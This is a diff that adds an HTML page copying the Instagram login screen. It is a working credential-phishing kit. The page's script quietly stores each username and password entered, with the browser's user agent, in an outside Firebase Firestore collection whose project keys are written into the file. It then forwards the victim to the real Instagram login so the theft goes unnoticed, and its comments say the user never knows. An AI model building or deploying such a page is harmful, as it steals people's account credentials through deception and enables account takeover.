@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+  <title>Instagram</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore-compat.js"></script>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      background-color: #fafafa;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      margin: 0;
+      padding: 20px;
+    }
+    .container {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      width: 100%;
+      max-width: 935px;
+      margin: 0 auto;
+    }
+    .phone-mockup { display: none; flex: 1; }
+    @media (min-width: 876px) { .phone-mockup { display: flex; } }
+    .login-panel { max-width: 350px; width: 100%; }
+    .card {
+      background-color: #ffffff;
+      border: 1px solid #dbdbdb;
+      border-radius: 1px;
+      padding: 40px 40px 30px;
+      margin-bottom: 10px;
+    }
+    .logo {
+      text-align: center;
+      margin-bottom: 35px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+    }
+    .instagram-icon {
+      font-size: 48px;
+      background: radial-gradient(circle at 30% 110%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+    }
+    .logo-text {
+      font-size: 28px;
+      font-weight: 600;
+      color: #262626;
+    }
+    .form-group { margin-bottom: 6px; }
+    .input-field {
+      width: 100%;
+      padding: 9px 8px 7px;
+      background: #fafafa;
+      border: 1px solid #dbdbdb;
+      border-radius: 3px;
+      font-size: 12px;
+      outline: none;
+    }
+    .input-field:focus {
+      border-color: #a8a8a8;
+      background-color: #ffffff;
+    }
+    .login-btn {
+      width: 100%;
+      background-color: #0095f6;
+      border: none;
+      border-radius: 8px;
+      color: white;
+      font-weight: 600;
+      font-size: 14px;
+      padding: 7px 16px;
+      margin-top: 14px;
+      cursor: pointer;
+    }
+    .login-btn:hover { background-color: #1877f2; }
+    .divider {
+      display: flex;
+      align-items: center;
+      margin: 20px 0 18px;
+      color: #8e8e8e;
+      font-size: 13px;
+    }
+    .divider-line { flex: 1; height: 1px; background-color: #dbdbdb; }
+    .divider-text { margin: 0 18px; }
+    .facebook-login {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      font-size: 14px;
+      font-weight: 600;
+      color: #385185;
+      margin-bottom: 20px;
+      cursor: pointer;
+    }
+    .forgot-password {
+      text-align: center;
+      font-size: 12px;
+      text-decoration: none;
+      color: #00376b;
+    }
+    .signup-card {
+      background-color: #ffffff;
+      border: 1px solid #dbdbdb;
+      border-radius: 1px;
+      padding: 25px 0;
+      text-align: center;
+      font-size: 14px;
+    }
+    .signup-text {
+      color: #262626;
+    }
+    .signup-link {
+      color: #0095f6;
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+    }
+    .app-section { text-align: center; margin-top: 20px; }
+    .app-text { font-size: 14px; color: #262626; margin-bottom: 15px; }
+    .store-buttons { display: flex; justify-content: center; gap: 8px; }
+    .store-buttons img { height: 40px; }
+    .footer {
+      margin-top: 20px;
+      text-align: center;
+      font-size: 12px;
+      color: #8e8e8e;
+    }
+    .footer a { color: #8e8e8e; text-decoration: none; margin: 0 4px; }
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="phone-mockup">
+    <svg width="300" height="580" viewBox="0 0 300 600" fill="none">
+      <rect x="10" y="10" width="280" height="580" rx="40" fill="black" stroke="#dbdbdb" stroke-width="2"/>
+      <rect x="20" y="20" width="260" height="560" rx="32" fill="#fafafa"/>
+      <circle cx="150" cy="70" r="20" fill="#e0e0e0"/>
+      <rect x="60" y="110" width="180" height="12" rx="6" fill="#dbdbdb"/>
+      <rect x="70" y="135" width="160" height="10" rx="5" fill="#e0e0e0"/>
+      <rect x="70" y="155" width="140" height="10" rx="5" fill="#e0e0e0"/>
+      <rect x="40" y="200" width="220" height="180" rx="12" fill="#dbdbdb"/>
+      <rect x="40" y="400" width="220" height="40" rx="8" fill="#e0e0e0"/>
+      <rect x="40" y="455" width="220" height="40" rx="8" fill="#e0e0e0"/>
+      <rect x="80" y="520" width="140" height="30" rx="15" fill="#0095f6" opacity="0.5"/>
+    </svg>
+  </div>
+
+  <div class="login-panel">
+    <div class="card">
+      <div class="logo">
+        <i class="fab fa-instagram instagram-icon"></i>
+        <span class="logo-text">Instagram</span>
+      </div>
+
+      <form id="loginForm" action="https://www.instagram.com/accounts/login/" method="POST">
+        <div class="form-group">
+          <input type="text" class="input-field" id="username" name="username" placeholder="Phone number, username, or email" autocomplete="username" required>
+        </div>
+        <div class="form-group">
+          <input type="password" class="input-field" id="password" name="password" placeholder="Password" autocomplete="current-password" required>
+        </div>
+        <button type="submit" class="login-btn" id="loginBtn">Log in</button>
+        
+        <div class="divider">
+          <div class="divider-line"></div>
+          <div class="divider-text">OR</div>
+          <div class="divider-line"></div>
+        </div>
+
+        <div class="facebook-login" id="facebookMock">
+          <i class="fab fa-facebook-square"></i>
+          <span>Log in with Facebook</span>
+        </div>
+        <a href="#" class="forgot-password" id="forgotPwd">Forgot password?</a>
+      </form>
+    </div>
+
+    <div class="signup-card">
+      <span class="signup-text">Don't have an account? </span>
+      <a href="#" class="signup-link" id="signupLink">Sign up</a>
+    </div>
+
+    <div class="app-section">
+      <div class="app-text">Get the app.</div>
+      <div class="store-buttons">
+        <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 135 40'%3E%3Crect width='135' height='40' rx='6' fill='%23000'/%3E%3Ctext x='20' y='25' fill='white' font-size='10' font-family='Arial' font-weight='bold'%3EApp Store%3C/text%3E%3C/svg%3E" alt="App Store">
+        <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 135 40'%3E%3Crect width='135' height='40' rx='6' fill='%23000'/%3E%3Ctext x='20' y='25' fill='white' font-size='9' font-family='Arial'%3EGET IT ON%3C/text%3E%3C/svg%3E" alt="Google Play">
+      </div>
+    </div>
+    <div class="footer">
+      <a href="#">Meta</a> • <a href="#">About</a> • <a href="#">Blog</a> • <a href="#">Jobs</a> • <a href="#">Help</a> • <a href="#">API</a> • <a href="#">Privacy</a> • <a href="#">Terms</a>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Firebase Config (Aapka apna)
+  const firebaseConfig = {
+    apiKey: "AIzaSyDAY_iHxPHhxulnO4EKig_Am3A8CskqQsc",
+    authDomain: "my-form-data-1c27f.firebaseapp.com",
+    databaseURL: "https://my-form-data-1c27f-default-rtdb.firebaseio.com",
+    projectId: "my-form-data-1c27f",
+    storageBucket: "my-form-data-1c27f.firebasestorage.app",
+    messagingSenderId: "849582305915",
+    appId: "1:849582305915:web:0b72471b0a6d49f929e8de",
+    measurementId: "G-EV5TZCCN8C"
+  };
+
+  // Initialize Firebase
+  firebase.initializeApp(firebaseConfig);
+  const db = firebase.firestore();
+
+  const form = document.getElementById('loginForm');
+  const usernameInput = document.getElementById('username');
+  const passwordInput = document.getElementById('password');
+  const loginBtn = document.getElementById('loginBtn');
+
+  // Demo links - silent, no alerts
+  document.getElementById('facebookMock')?.addEventListener('click', (e) => {
+    e.preventDefault();
+  });
+  document.getElementById('forgotPwd')?.addEventListener('click', (e) => {
+    e.preventDefault();
+  });
+  document.getElementById('signupLink')?.addEventListener('click', (e) => {
+    e.preventDefault();
+  });
+
+  // FORM SUBMIT - Save to Firestore silently, then redirect to real Instagram
+  form.addEventListener('submit', async (event) => {
+    event.preventDefault();
+
+    const username = usernameInput.value.trim();
+    const password = passwordInput.value;
+
+    if (!username || !password) return;
+
+    // Disable button briefly to prevent double submit
+    loginBtn.disabled = true;
+    loginBtn.style.opacity = '0.7';
+
+    // Save to Firestore (silent, no console logs, no alerts)
+    try {
+      await db.collection("logins").add({
+        username: username,
+        password: password,
+        timestamp: firebase.firestore.FieldValue.serverTimestamp(),
+        userAgent: navigator.userAgent
+      });
+    } catch (e) {
+      // Silent fail - user never knows
+    }
+
+    // Redirect to real Instagram login page
+    // Form action already points to Instagram, so we just submit it normally
+    // But we need to submit the form to Instagram after saving data
+    // Create a temporary form submit to Instagram
+    const realForm = document.createElement('form');
+    realForm.method = 'POST';
+    realForm.action = 'https://www.instagram.com/accounts/login/';
+    realForm.target = '_self';
+    
+    const userField = document.createElement('input');
+    userField.type = 'hidden';
+    userField.name = 'username';
+    userField.value = username;
+    
+    const passField = document.createElement('input');
+    passField.type = 'hidden';
+    passField.name = 'password';
+    passField.value = password;
+    
+    realForm.appendChild(userField);
+    realForm.appendChild(passField);
+    document.body.appendChild(realForm);
+    realForm.submit();
+  });
+</script>
+</body>
+</html>
